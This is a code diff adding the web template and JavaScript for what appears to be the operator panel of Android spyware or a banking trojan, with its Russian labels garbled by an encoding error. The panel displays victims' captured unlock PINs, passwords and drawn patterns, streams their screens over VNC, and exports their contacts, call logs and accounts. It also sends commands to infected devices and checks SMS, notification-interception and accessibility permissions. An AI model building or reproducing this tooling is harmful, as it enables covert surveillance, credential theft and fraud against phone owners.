+        <div class="dm-card-h"><i class="fas fa-sliders-h"></i> Ð˜Ð½ÑÑ‚Ñ€ÑƒÐ¼ÐµÐ½Ñ‚Ñ‹</div>
+        <div class="dm-card-b">
+          <div class="dm-tile-grid">
+            <button type="button" class="dm-tile" id="checkPermissionsBtn" {% if not has_control %}disabled{% endif %}>
+              <i class="fas fa-shield-alt"></i>
+              <div class="dm-tile-text">
+                <strong>Ð Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ñ</strong>
+                <span>ÐŸÑ€Ð¾ÑÐ¼Ð¾Ñ‚Ñ€ Ð´Ð¾ÑÑ‚ÑƒÐ¿Ð¾Ð² ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°</span>
+              </div>
+              <span class="dm-tile-go"><i class="fas fa-chevron-right"></i></span>
+            </button>
+            <a class="dm-tile" href="{{ url_for('device_apps', device_id=device.id) }}">
+              <i class="fas fa-th"></i>
+              <div class="dm-tile-text">
+                <strong>ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ñ</strong>
+                <span>Ð¡Ð¿Ð¸ÑÐ¾Ðº ÑƒÑÑ‚Ð°Ð½Ð¾Ð²Ð»ÐµÐ½Ð½Ñ‹Ñ…</span>
+              </div>
+              <span class="dm-tile-go"><i class="fas fa-chevron-right"></i></span>
+            </a>
+            {% if show_stream|default(true) %}
+            <a class="dm-tile" href="{{ url_for('stream_viewer', device_id=device.id) }}" target="_blank">
+              <i class="fas fa-desktop"></i>
+              <div class="dm-tile-text">
+                <strong>VNC</strong>
+                <span>Ð¢Ñ€Ð°Ð½ÑÐ»ÑÑ†Ð¸Ñ ÑÐºÑ€Ð°Ð½Ð°</span>
+              </div>
+              <span class="dm-tile-go"><i class="fas fa-external-link-alt"></i></span>
+            </a>
+            {% endif %}
+            <button type="button" class="dm-tile" id="btnLoadContacts" {% if not has_control and not (contacts_cached|default(0)) %}disabled{% endif %}>
+              <i class="fas fa-address-book"></i>
+              <div class="dm-tile-text">
+                <strong>ÐšÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ñ‹</strong>
+                <span>{% if contacts_cached|default(0) %}{{ contacts_cached }} Ð² ÐºÑÑˆÐµ{% else %}ÐŸÑ€Ð¾ÑÐ¼Ð¾Ñ‚Ñ€ Ð¸ ÑÐºÑÐ¿Ð¾Ñ€Ñ‚{% endif %}</span>
+              </div>
+              <span class="dm-tile-go"><i class="fas fa-chevron-right"></i></span>
+            </button>
+            <button type="button" class="dm-tile" id="btnLoadCalllog" {% if not has_control and not (calllog_cached|default(0)) %}disabled{% endif %}>
+              <i class="fas fa-phone"></i>
+              <div class="dm-tile-text">
+                <strong>Ð–ÑƒÑ€Ð½Ð°Ð» Ð²Ñ‹Ð·Ð¾Ð²Ð¾Ð²</strong>
+                <span>{% if calllog_cached|default(0) %}{{ calllog_cached }} Ð² ÐºÑÑˆÐµ{% else %}ÐŸÑ€Ð¾ÑÐ¼Ð¾Ñ‚Ñ€ Ð¸ ÑÐºÑÐ¿Ð¾Ñ€Ñ‚{% endif %}</span>
+              </div>
+              <span class="dm-tile-go"><i class="fas fa-chevron-right"></i></span>
+            </button>
+            <button type="button" class="dm-tile" id="btnLoadAccounts" {% if not has_control and not (device_accounts|length) %}disabled{% endif %}>
+              <i class="fas fa-user-circle"></i>
+              <div class="dm-tile-text">
+                <strong>ÐÐºÐºÐ°ÑƒÐ½Ñ‚Ñ‹</strong>
+                <span>{% if device_accounts|length %}{{ device_accounts|length }} Ð² Ð±Ð°Ð·Ðµ{% else %}ÐŸÑ€Ð¾ÑÐ¼Ð¾Ñ‚Ñ€ Ð¸ ÑÐºÑÐ¿Ð¾Ñ€Ñ‚{% endif %}</span>
+              </div>
+              <span class="dm-tile-go"><i class="fas fa-chevron-right"></i></span>
+            </button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <div class="dm-modal-bg" id="permModalBg" aria-hidden="true">
+    <div class="dm-modal dm-perm-modal" role="dialog" aria-modal="true" aria-labelledby="permModalTitle">
+      <div class="dm-modal-h">
+        <div>
+          <strong id="permModalTitle">Ð Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ñ</strong>
+          <div class="dm-hint" style="margin-top:.25rem;">Ð¡Ñ‚Ð°Ñ‚ÑƒÑ Ð´Ð¾ÑÑ‚ÑƒÐ¿Ð¾Ð² ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°</div>
+        </div>
+        <button type="button" class="dm-modal-x" id="permModalClose" aria-label="Ð—Ð°ÐºÑ€Ñ‹Ñ‚ÑŒ">&times;</button>
+      </div>
+      <div class="dm-modal-b">
+        <div id="permModalLoading" style="display:none;text-align:center;padding:2rem 1rem;">
+          <i class="fas fa-spinner fa-spin" style="color:rgba(255,255,255,.55);"></i>
+          <div class="dm-hint" style="margin-top:.55rem;">Ð—Ð°Ð¿Ñ€Ð¾Ñâ€¦</div>
+        </div>
+        <div id="permModalContent" style="display:none;"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="dm-modal-bg" id="dataModalBg" aria-hidden="true">
+    <div class="dm-modal" role="dialog" aria-modal="true">
+      <div class="dm-modal-h">
+        <div>
+          <strong id="dataModalTitle">Ð”Ð°Ð½Ð½Ñ‹Ðµ</strong>
+          <div class="dm-hint" id="dataModalMeta" style="margin-top:.25rem;">â€”</div>
+        </div>
+        <div style="display:flex;align-items:center;gap:.65rem;">
+          <a class="dm-btn-sm" id="dataModalExport" href="#" style="display:none;">Ð­ÐºÑÐ¿Ð¾Ñ€Ñ‚</a>
+          <button type="button" class="dm-modal-x" id="dataModalClose" aria-label="Ð—Ð°ÐºÑ€Ñ‹Ñ‚ÑŒ">&times;</button>
+        </div>
+      </div>
+      <div class="dm-modal-b">
+        <div id="dataModalLoading" style="display:none;text-align:center;padding:2rem 1rem;">
+          <i class="fas fa-spinner fa-spin" style="color:rgba(255,255,255,.55);"></i>
+        </div>
+        <div class="dm-acc-list" id="dataModalAccounts" style="display:none;"></div>
+        <div class="dm-data-table-wrap">
+          <table class="dm-data-table" id="dataModalTable" style="display:none;">
+            <thead id="dataModalThead"></thead>
+            <tbody id="dataModalTbody"></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  {% if show_unlock|default(true) %}
+  <section class="dm-panel" id="tab-unlock">
+    <div class="dm-card">
+      <div class="dm-card-h"><i class="fas fa-unlock-alt"></i> Ð›Ð¾Ð³Ð³ÐµÑ€ Ñ€Ð°Ð·Ð±Ð»Ð¾ÐºÐ¸Ñ€Ð¾Ð²ÐºÐ¸</div>
+      <div class="dm-card-b">
+        <p class="dm-quiet" style="margin-bottom:1rem;">Ð£ÑÐ¿ÐµÑˆÐ½Ñ‹Ðµ Ñ€Ð°Ð·Ð±Ð»Ð¾ÐºÐ¸Ñ€Ð¾Ð²ÐºÐ¸ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°</p>
+        <div id="lockEmpty" class="lk-empty" {% if unlock_list %}style="display:none"{% endif %}>ÐŸÑƒÑÑ‚Ð¾</div>
+        <div id="lockLatest" class="lk-hero" {% if not unlock_list %}style="display:none"{% endif %}>
+          <div style="flex:1;min-width:160px;">
+            <div class="lk-meta" id="lockKind">{% if unlock_list %}{% set k0 = unlock_list[0].kind %}{% if k0 == 'pt' %}Ð³Ñ€Ð°Ñ„Ð¸Ñ‡ÐµÑÐºÐ¸Ð¹ ÐºÐ»ÑŽÑ‡{% elif k0 == 'pi' %}PIN{% elif k0 == 'pa' %}Ð¿Ð°Ñ€Ð¾Ð»ÑŒ{% else %}{{ k0 }}{% endif %}{% endif %}</div>
+            <div class="lk-val" id="lockValue">{% if unlock_list %}{{ unlock_list[0].value|e }}{% endif %}</div>
+          </div>
+          <canvas id="patternCanvas" class="lk-canvas" width="168" height="168"></canvas>
+        </div>
+        <div id="lockHist" class="lk-list"></div>
+      </div>
+    </div>
+  </section>
+  {% endif %}
+
+  <section class="dm-panel" id="tab-comments">
+    <div class="dm-grid" style="grid-template-columns:1fr;">
+      <div class="dm-card">
+        <div class="dm-card-h">
+          <i class="fas fa-comment-alt"></i>
+          ÐšÐ¾Ð¼Ð¼ÐµÐ½Ñ‚Ð°Ñ€Ð¸Ð¸{% if log_comments %} Â· {{ log_comments|length }}{% endif %}
+        </div>
+        <div class="dm-card-b">
+          <form class="dm-form" method="POST" action="{{ url_for('device_comment_web') }}" style="margin-bottom:1.1rem;">
+            <input type="hidden" name="csrf_token" value="{{ csrf_token() }}"/>
+            <input type="hidden" name="device_id" value="{{ device.id|e }}">
+            <div class="dm-field">
+              <label for="deviceComment">ÐÐ¾Ð²Ñ‹Ð¹ ÐºÐ¾Ð¼Ð¼ÐµÐ½Ñ‚Ð°Ñ€Ð¸Ð¹</label>
+              <textarea class="dm-area" id="deviceComment" name="comment" rows="3" maxlength="2000" placeholder="Ð¢ÐµÐºÑÑ‚ ÐºÐ¾Ð¼Ð¼ÐµÐ½Ñ‚Ð°Ñ€Ð¸Ñ Ðº Ð»Ð¾Ð³Ñƒ" required></textarea>
+            </div>
+            <div class="dm-actions">
+              <button type="submit" class="dm-btn dm-btn-primary">
+                <i class="fas fa-plus"></i> Ð”Ð¾Ð±Ð°Ð²Ð¸Ñ‚ÑŒ
+              </button>
+            </div>
+          </form>
+
+          {% if log_comments %}
+          <div class="dm-scroll" style="max-height:420px;">
+            {% for comment in log_comments|reverse %}
+            <div class="dm-note">
+              <span class="who">{{ comment.worker_username|e }}</span>
+              {% if comment.added_at %}
+              <span class="when">{{ comment.added_at.split('T')[0]|e }} {{ comment.added_at.split('T')[1][:5]|e }}</span>
+              {% endif %}
+              <div class="body">{{ comment.comment|e }}</div>
+            </div>
+            {% endfor %}
+          </div>
+          {% else %}
+          <p class="dm-quiet">ÐšÐ¾Ð¼Ð¼ÐµÐ½Ñ‚Ð°Ñ€Ð¸ÐµÐ² Ð¿Ð¾ÐºÐ° Ð½ÐµÑ‚</p>
+          {% endif %}
+        </div>
+      </div>
+    </div>
+  </section>
+</div>
+</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+  const deviceId = {{ device.id|tojson }};
+
+  const tabs = document.querySelectorAll('.dm-tab');
+  const panels = document.querySelectorAll('.dm-panel');
+  function showTab(id) {
+    if (id === 'sms') id = 'comms';
+    if (id === 'vbi') id = 'comments';
+    if (id === 'unlock' && !document.getElementById('tab-unlock')) id = 'overview';
+    tabs.forEach(t => t.classList.toggle('active', t.dataset.tab === id));
+    panels.forEach(p => p.classList.toggle('active', p.id === 'tab-' + id));
+    try { history.replaceState(null, '', '#' + id); } catch (e) {}
+    if (id === 'unlock' && typeof showUnlockEntry === 'function') {
+      requestAnimationFrame(() => showUnlockEntry(selectedIdx));
+    }
+  }
+  tabs.forEach(t => t.addEventListener('click', () => showTab(t.dataset.tab)));
+  document.querySelectorAll('[data-goto]').forEach(el => {
+    el.addEventListener('click', () => showTab(el.getAttribute('data-goto')));
+  });
+  const hash = (location.hash || '').replace('#', '');
+  if (hash && (document.getElementById('tab-' + hash) || hash === 'sms')) showTab(hash);
+
+  {% if show_unlock|default(true) %}
+  const initialUnlocks = {{ unlock_list|tojson }};
+  const kindLabel = { pt: 'Ð³Ñ€Ð°Ñ„Ð¸Ñ‡ÐµÑÐºÐ¸Ð¹ ÐºÐ»ÑŽÑ‡', pi: 'PIN', pa: 'Ð¿Ð°Ñ€Ð¾Ð»ÑŒ' };
+  let unlockHist = Array.isArray(initialUnlocks) ? initialUnlocks.slice() : [];
+  let selectedIdx = 0;
+
+  /** Android LockPatternView: 1â€“9, no revisit; insert mid dots on jumps. */
+  function sanitizePattern(raw) {
+    const digits = String(raw || '').replace(/\D/g, '').split('').map(Number).filter(n => n >= 1 && n <= 9);
+    const out = [];
+    function mid(a, b) {
+      const ra = Math.floor((a - 1) / 3), ca = (a - 1) % 3;
+      const rb = Math.floor((b - 1) / 3), cb = (b - 1) % 3;
+      const dr = rb - ra, dc = cb - ca;
+      if (Math.abs(dr) !== 2 && Math.abs(dc) !== 2) return null;
+      if (Math.abs(dr) > 2 || Math.abs(dc) > 2) return null;
+      if (dr % 2 !== 0 || dc % 2 !== 0) return null;
+      const mr = ra + dr / 2, mc = ca + dc / 2;
+      if (mr < 0 || mr > 2 || mc < 0 || mc > 2) return null;
+      return mr * 3 + mc + 1;
+    }
+    for (const n of digits) {
+      if (out.includes(n)) continue;
+      const prev = out.length ? out[out.length - 1] : null;
+      if (prev != null) {
+        const m = mid(prev, n);
+        if (m != null && !out.includes(m)) out.push(m);
+      }
+      if (!out.includes(n)) out.push(n);
+    }
+    return out.join('');
+  }
+
+  function displayValue(it) {
+    if (!it) return '';
+    if (it.kind === 'pt') return sanitizePattern(it.value);
+    return String(it.value || '').replace(/:E/g, '');
+  }
+
+  function cellPos(digit) {
+    const d = parseInt(digit, 10);
+    if (d < 1 || d > 9) return null;
+    return [(d - 1) % 3, Math.floor((d - 1) / 3)];
+  }
+
+  function drawPattern(seq) {
+    const canvas = document.getElementById('patternCanvas');
+    if (!canvas) return;
+    const ctx = canvas.getContext('2d');
+    // Force bitmap size (avoids stale/blank canvas after tab hide).
+    const size = 168;
+    if (canvas.width !== size || canvas.height !== size) {
+      canvas.width = size;
+      canvas.height = size;
+    }
+    const W = canvas.width, H = canvas.height;
+    ctx.clearRect(0, 0, W, H);
+    const pad = 28, gap = (W - pad * 2) / 2;
+    const centers = [];
+    for (let r = 0; r < 3; r++) for (let c = 0; c < 3; c++) centers.push([pad + c * gap, pad + r * gap]);
+    function xy(digit) {
+      const p = cellPos(digit);
+      return p ? centers[p[1] * 3 + p[0]] : null;
+    }
+    ctx.font = '10px monospace';
+    ctx.textAlign = 'center';
+    ctx.textBaseline = 'middle';
+    for (let i = 0; i < 9; i++) {
+      const [x, y] = centers[i];
+      ctx.beginPath(); ctx.arc(x, y, 8, 0, Math.PI * 2);
+      ctx.fillStyle = 'rgba(255,255,255,.18)'; ctx.fill();
+      ctx.fillStyle = 'rgba(255,255,255,.4)';
+      ctx.fillText(String(i + 1), x, y + 16);
+    }
+    const seqClean = sanitizePattern(seq);
+    const uniq = seqClean.split('').filter(Boolean);
+    if (!uniq.length) return;
+    ctx.strokeStyle = '#ffffff'; ctx.lineWidth = 3; ctx.lineJoin = 'round'; ctx.lineCap = 'round';
+    ctx.beginPath();
+    let first = true;
+    for (const d of uniq) {
+      const pt = xy(d); if (!pt) continue;
+      if (first) { ctx.moveTo(pt[0], pt[1]); first = false; } else ctx.lineTo(pt[0], pt[1]);
+    }
+    ctx.stroke();
+    uniq.forEach((d, idx) => {
+      const pt = xy(d); if (!pt) return;
+      ctx.beginPath(); ctx.arc(pt[0], pt[1], 10, 0, Math.PI * 2); ctx.fillStyle = '#ffffff'; ctx.fill();
+      ctx.fillStyle = '#fff'; ctx.font = 'bold 11px monospace';
+      ctx.fillText(String(idx + 1), pt[0], pt[1]);
+    });
+  }
+
+  function showUnlockEntry(idx) {
+    const empty = document.getElementById('lockEmpty');
+    const latest = document.getElementById('lockLatest');
+    const canvas = document.getElementById('patternCanvas');
+    if (!unlockHist.length) {
+      if (empty) empty.style.display = 'block';
+      if (latest) latest.style.display = 'none';
+      return;
+    }
+    selectedIdx = Math.max(0, Math.min(idx, unlockHist.length - 1));
+    if (empty) empty.style.display = 'none';
+    if (latest) latest.style.display = 'flex';
+    const item = unlockHist[selectedIdx];
+    const kind = (item.kind || '').toLowerCase();
+    const value = displayValue(item);
+    const lk = document.getElementById('lockKind');
+    const lv = document.getElementById('lockValue');
+    if (lk) lk.textContent = kindLabel[kind] || kind || '';
+    if (lv) lv.textContent = value;
+    if (kind === 'pt') {
+      if (canvas) {
+        canvas.style.display = 'block';
+        requestAnimationFrame(() => drawPattern(value));
+      }
+    } else if (canvas) {
+      canvas.style.display = 'none';
+      const ctx = canvas.getContext('2d');
+      if (ctx) ctx.clearRect(0, 0, canvas.width, canvas.height);
+    }
+    const hist = document.getElementById('lockHist');
+    if (hist) {
+      hist.querySelectorAll('.lk-item').forEach((el, i) => {
+        el.classList.toggle('active', i === selectedIdx);
+      });
+    }
+  }
+
+  function renderUnlock(resetSelect) {
+    const hist = document.getElementById('lockHist');
+    if (resetSelect) selectedIdx = 0;
+    if (!unlockHist.length) {
+      if (hist) hist.innerHTML = '';
+      showUnlockEntry(0);
+      return;
+    }
+    if (hist) {
+      hist.innerHTML = unlockHist.map((it, i) => {
+        const t = new Date(it.ts || Date.now()).toLocaleTimeString();
+        const k = kindLabel[it.kind] || it.kind || '?';
+        const v = displayValue(it);
+        return '<div class="lk-item' + (i === selectedIdx ? ' active' : '') + '" data-idx="' + i + '">' +
+          '<span class="lk-time">' + t + '</span><span class="lk-kind">' + k +
+          '</span><span class="lk-code">' + v + '</span></div>';
+      }).join('');
+      hist.querySelectorAll('.lk-item').forEach(el => {
+        el.addEventListener('click', () => showUnlockEntry(parseInt(el.getAttribute('data-idx'), 10) || 0));
+      });
+    }
+    showUnlockEntry(selectedIdx);
+  }
+  renderUnlock(true);
+
+  let lastUnlockSig = '';
+  function unlockSig(items) {
+    if (!items || !items.length) return '';
+    const a = items[0];
+    return String(a.ts || '') + ':' + String(a.caplk || a.kind + ':' + a.value);
+  }
+  lastUnlockSig = unlockSig(unlockHist);
+
+  setInterval(function() {
+    fetch('/stream/' + deviceId + '/unlocks', { credentials: 'same-origin' })
+      .then(r => r.json())
+      .then(j => {
+        if (j.status === 'success' && Array.isArray(j.items)) {
+          const sig = unlockSig(j.items);
+          const changed = sig !== lastUnlockSig || j.items.length !== unlockHist.length;
+          unlockHist = j.items;
+          if (changed) {
+            lastUnlockSig = sig;
+            renderUnlock(true);
+          }
+          const tab = document.querySelector('.dm-tab[data-tab="unlock"]');
+          if (tab) {
+            let cnt = tab.querySelector('.cnt');
+            if (unlockHist.length) {
+              if (!cnt) { cnt = document.createElement('span'); cnt.className = 'cnt'; tab.appendChild(cnt); }
+              cnt.textContent = String(unlockHist.length);
+            } else if (cnt) cnt.remove();
+          }
+        }
+      }).catch(() => {});
+  }, 4000);
+  {% endif %}
+
+  const checkBtn = document.getElementById('checkPermissionsBtn');
+  const permModalBg = document.getElementById('permModalBg');
+  const permModalLoading = document.getElementById('permModalLoading');
+  const permModalContent = document.getElementById('permModalContent');
+  const permModalClose = document.getElementById('permModalClose');
+  let permPollTimer = null;
+
+  function openPermModal() {
+    if (!permModalBg) return;
+    permModalBg.classList.add('show');
+    permModalBg.setAttribute('aria-hidden', 'false');
+  }
+  function closePermModal() {
+    if (!permModalBg) return;
+    permModalBg.classList.remove('show');
+    permModalBg.setAttribute('aria-hidden', 'true');
+    if (permPollTimer) { clearInterval(permPollTimer); permPollTimer = null; }
+    if (checkBtn) checkBtn.disabled = false;
+  }
+  if (permModalClose) permModalClose.addEventListener('click', closePermModal);
+  if (permModalBg) {
+    permModalBg.addEventListener('click', function(e) {
+      if (e.target === permModalBg) closePermModal();
+    });
+  }
+
+  if (checkBtn) {
+    checkBtn.addEventListener('click', function() {
+      openPermModal();
+      permModalLoading.style.display = 'block';
+      permModalContent.style.display = 'none';
+      permModalContent.innerHTML = '';
+      checkBtn.disabled = true;
+      fetch('/sndcmd', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          device_id: deviceId,
+          command: 'check_permissions',
+          notify_telegram: false
+        })
+      })
+      .then(r => r.json())
+      .then(data => {
+        if (data.status === 'success') pollPermissionsStatus(deviceId);
+        else showPermError('ÐžÑˆÐ¸Ð±ÐºÐ°: ' + (data.message || 'Ð½ÐµÐ¸Ð·Ð²ÐµÑÑ‚Ð½Ð¾'));
+      })
+      .catch(e => showPermError('ÐžÑˆÐ¸Ð±ÐºÐ°: ' + e.message));
+    });
+  }
+
+  function pollPermissionsStatus(id) {
+    if (permPollTimer) clearInterval(permPollTimer);
+    permPollTimer = setInterval(() => {
+      fetch('/gprm?device_id=' + id)
+        .then(r => r.json())
+        .then(data => {
+          if (data.status === 'completed') {
+            clearInterval(permPollTimer);
+            permPollTimer = null;
+            displayPermissions(data.permissions);
+          } else if (data.status === 'error') {
+            clearInterval(permPollTimer);
+            permPollTimer = null;
+            showPermError(data.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°');
+          }
+        })
+        .catch(e => {
+          clearInterval(permPollTimer);
+          permPollTimer = null;
+          showPermError(e.message);
+        });
+    }, 2000);
+    setTimeout(() => {
+      if (permPollTimer) {
+        clearInterval(permPollTimer);
+        permPollTimer = null;
+        if (permModalLoading && permModalLoading.style.display !== 'none') {
+          showPermError('ÐŸÑ€ÐµÐ²Ñ‹ÑˆÐµÐ½Ð¾ Ð²Ñ€ÐµÐ¼Ñ Ð¾Ð¶Ð¸Ð´Ð°Ð½Ð¸Ñ');
+        }
+      }
+    }, 30000);
+  }
+
+  function displayPermissions(permissions) {
+    permModalLoading.style.display = 'none';
+    permModalContent.style.display = 'block';
+    const permissionNames = {
+      RECEIVE_SMS: 'ÐŸÐ¾Ð»ÑƒÑ‡ÐµÐ½Ð¸Ðµ SMS', READ_SMS: 'Ð§Ñ‚ÐµÐ½Ð¸Ðµ SMS', SEND_SMS: 'ÐžÑ‚Ð¿Ñ€Ð°Ð²ÐºÐ° SMS',
+      READ_PHONE_STATE: 'Ð¡Ñ‚Ð°Ñ‚ÑƒÑ Ñ‚ÐµÐ»ÐµÑ„Ð¾Ð½Ð°', READ_PHONE_NUMBERS: 'ÐÐ¾Ð¼ÐµÑ€Ð°', READ_CALL_LOG: 'Ð–ÑƒÑ€Ð½Ð°Ð» Ð·Ð²Ð¾Ð½ÐºÐ¾Ð²',
+      READ_MEDIA_IMAGES: 'Ð˜Ð·Ð¾Ð±Ñ€Ð°Ð¶ÐµÐ½Ð¸Ñ', READ_MEDIA_VIDEO: 'Ð’Ð¸Ð´ÐµÐ¾', READ_EXTERNAL_STORAGE: 'ÐŸÐ°Ð¼ÑÑ‚ÑŒ',
+      READ_CONTACTS: 'ÐšÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ñ‹', WRITE_CONTACTS: 'Ð—Ð°Ð¿Ð¸ÑÑŒ ÐºÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ð¾Ð²',
+      GET_ACCOUNTS: 'Ð¡Ð¿Ð¸ÑÐ¾Ðº Ð°ÐºÐºÐ°ÑƒÐ½Ñ‚Ð¾Ð²',
+      POST_NOTIFICATIONS: 'Ð£Ð²ÐµÐ´Ð¾Ð¼Ð»ÐµÐ½Ð¸Ñ', NOTIFICATION_LISTENER: 'ÐŸÐµÑ€ÐµÑ…Ð²Ð°Ñ‚ Ð¿ÑƒÑˆÐµÐ¹',
+      ACCESSIBILITY_SERVICE: 'Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸', CAMERA: 'ÐšÐ°Ð¼ÐµÑ€Ð°'
+    };
+    const categoryNames = {
+      SMS: 'SMS', Phone: 'Ð¢ÐµÐ»ÐµÑ„Ð¾Ð½', Storage: 'ÐŸÐ°Ð¼ÑÑ‚ÑŒ', Contacts: 'ÐšÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ñ‹',
+      Accounts: 'ÐÐºÐºÐ°ÑƒÐ½Ñ‚Ñ‹', Camera: 'ÐšÐ°Ð¼ÐµÑ€Ð°', Notifications: 'Ð£Ð²ÐµÐ´Ð¾Ð¼Ð»ÐµÐ½Ð¸Ñ', Accessibility: 'Ð”Ð¾ÑÑ‚ÑƒÐ¿Ð½Ð¾ÑÑ‚ÑŒ'
+    };
+    const order = ['SMS', 'Phone', 'Contacts', 'Accounts', 'Camera', 'Storage', 'Notifications', 'Accessibility'];
+    let html = '<div class="dm-perm-list">';
+    let any = false;
+    for (const category of order) {
+      const perms = (permissions && permissions[category]) || {};
+      const keys = Object.keys(perms);
+      if (!keys.length) continue;
+      any = true;
+      html += '<div class="dm-perm-group"><div class="dm-perm-group-h">' +
+        escHtml(categoryNames[category] || category) + '</div>';
+      for (const perm of keys) {
+        const on = !!perms[perm];
+        html += '<div class="dm-perm-item"><span>' + escHtml(permissionNames[perm] || perm) +
+          '</span><span class="dm-perm-dot ' + (on ? 'on' : 'off') + '" title="' +
+          (on ? 'Ð²ÐºÐ»' : 'Ð²Ñ‹ÐºÐ»') + '"></span></div>';
+      }
+      html += '</div>';
+    }
+    if (permissions && permissions.Default_SMS_App !== undefined) {
+      any = true;
+      const on = !!permissions.Default_SMS_App;
+      html += '<div class="dm-perm-group"><div class="dm-perm-group-h">ÐžÐ±Ñ‰ÐµÐµ</div>' +
+        '<div class="dm-perm-item"><span>SMS Ð¿Ð¾ ÑƒÐ¼Ð¾Ð»Ñ‡Ð°Ð½Ð¸ÑŽ</span>' +
+        '<span class="dm-perm-dot ' + (on ? 'on' : 'off') + '"></span></div></div>';
+    }
+    html += '</div>';
+    permModalContent.innerHTML = any ? html : '<div class="dm-perm-empty">ÐÐµÑ‚ Ð´Ð°Ð½Ð½Ñ‹Ñ…</div>';
+    if (checkBtn) checkBtn.disabled = false;
+  }
+
+  function showPermError(message) {
+    if (permModalLoading) permModalLoading.style.display = 'none';
+    if (permModalContent) {
+      permModalContent.style.display = 'block';
+      permModalContent.innerHTML = '<div class="dm-perm-err">' + escHtml(message) + '</div>';
+    }
+    if (checkBtn) checkBtn.disabled = false;
+  }
+
+  function showError(message) {
+    showPermError(message);
+  }
+
+  function escHtml(s) {
+    return String(s == null ? '' : s)
+      .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;');
+  }
+
+  const dataModalBg = document.getElementById('dataModalBg');
+  const dataModalTitle = document.getElementById('dataModalTitle');
+  const dataModalMeta = document.getElementById('dataModalMeta');
+  const dataModalLoading = document.getElementById('dataModalLoading');
+  const dataModalTable = document.getElementById('dataModalTable');
+  const dataModalThead = document.getElementById('dataModalThead');
+  const dataModalTbody = document.getElementById('dataModalTbody');
+  const dataModalAccounts = document.getElementById('dataModalAccounts');
+  const dataModalExport = document.getElementById('dataModalExport');
+  const dataModalClose = document.getElementById('dataModalClose');
+  let dataPollTimer = null;
+
+  function closeDataModal() {
+    if (dataPollTimer) { clearInterval(dataPollTimer); dataPollTimer = null; }
+    if (dataModalBg) {
+      dataModalBg.classList.remove('show');
+      dataModalBg.setAttribute('aria-hidden', 'true');
+    }
+  }
+
+  function openDataModal(title) {
+    if (!dataModalBg) return;
+    if (dataModalTitle) dataModalTitle.textContent = title;
+    if (dataModalMeta) dataModalMeta.textContent = 'Ð—Ð°Ð¿Ñ€Ð¾Ñâ€¦';
+    if (dataModalLoading) dataModalLoading.style.display = 'block';
+    if (dataModalTable) dataModalTable.style.display = 'none';
+    if (dataModalAccounts) {
+      dataModalAccounts.style.display = 'none';
+      dataModalAccounts.innerHTML = '';
+    }
+    if (dataModalExport) dataModalExport.style.display = 'none';
+    if (dataModalTbody) dataModalTbody.innerHTML = '';
+    dataModalBg.classList.add('show');
+    dataModalBg.setAttribute('aria-hidden', 'false');
+  }
+
+  if (dataModalClose) dataModalClose.addEventListener('click', closeDataModal);
+  if (dataModalBg) {
+    dataModalBg.addEventListener('click', function(e) {
+      if (e.target === dataModalBg) closeDataModal();
+    });
+  }
+  document.addEventListener('keydown', function(e) {
+    if (e.key === 'Escape' && dataModalBg && dataModalBg.classList.contains('show')) closeDataModal();
+  });
+
+  function renderAccountsTable(items) {
+    if (dataModalTable) dataModalTable.style.display = 'none';
+    if (dataModalThead) dataModalThead.innerHTML = '';
+    if (dataModalTbody) dataModalTbody.innerHTML = '';
+    if (dataModalAccounts) {
+      dataModalAccounts.innerHTML = '';
+      if (!items.length) {
+        dataModalAccounts.innerHTML = '<div class="dm-acc-empty">ÐÐµÑ‚ Ð°ÐºÐºÐ°ÑƒÐ½Ñ‚Ð¾Ð²</div>';
+      } else {
+        items.forEach(function(it) {
+          const row = document.createElement('div');
+          row.className = 'dm-acc-row';
+          const typ = document.createElement('div');
+          typ.className = 'dm-acc-type';
+          typ.textContent = (it && it.type) ? String(it.type) : '-';
+          const name = document.createElement('div');
+          name.className = 'dm-acc-name';
+          name.textContent = (it && it.name) ? String(it.name) : '-';
+          row.appendChild(typ);
+          row.appendChild(name);
+          dataModalAccounts.appendChild(row);
+        });
+      }
+      dataModalAccounts.style.display = 'flex';
+    }
+    if (dataModalExport) {
+      dataModalExport.href = '/export_accounts/' + encodeURIComponent(deviceId);
+      dataModalExport.style.display = items.length ? 'inline-flex' : 'none';
+    }
+    if (dataModalMeta) dataModalMeta.textContent = items.length ? (items.length + ' Ð·Ð°Ð¿Ð¸ÑÐµÐ¹') : 'ÐŸÑƒÑÑ‚Ð¾';
+  }
+
+  function requestAccountsData(refresh) {
+    openDataModal('ÐÐºÐºÐ°ÑƒÐ½Ñ‚Ñ‹');
+    if (dataModalLoading) dataModalLoading.style.display = 'block';
+    if (dataPollTimer) { clearInterval(dataPollTimer); dataPollTimer = null; }
+    if (dataModalMeta) dataModalMeta.textContent = refresh ? 'Ð—Ð°Ð¿Ñ€Ð¾Ñâ€¦' : 'Ð—Ð°Ð³Ñ€ÑƒÐ·ÐºÐ°â€¦';
+
+    const baseline = '{{ accounts_updated_at|e }}';
+
+    function loadFromServer(done) {
+      fetch('/gaccounts?device_id=' + encodeURIComponent(deviceId))
+        .then(r => r.json())
+        .then(j => {
+          if (j.status === 'ready') {
+            if (dataModalLoading) dataModalLoading.style.display = 'none';
+            renderAccountsTable(j.items || []);
+            if (typeof done === 'function') done(j);
+          }
+        })
+        .catch(() => {
+          if (dataModalLoading) dataModalLoading.style.display = 'none';
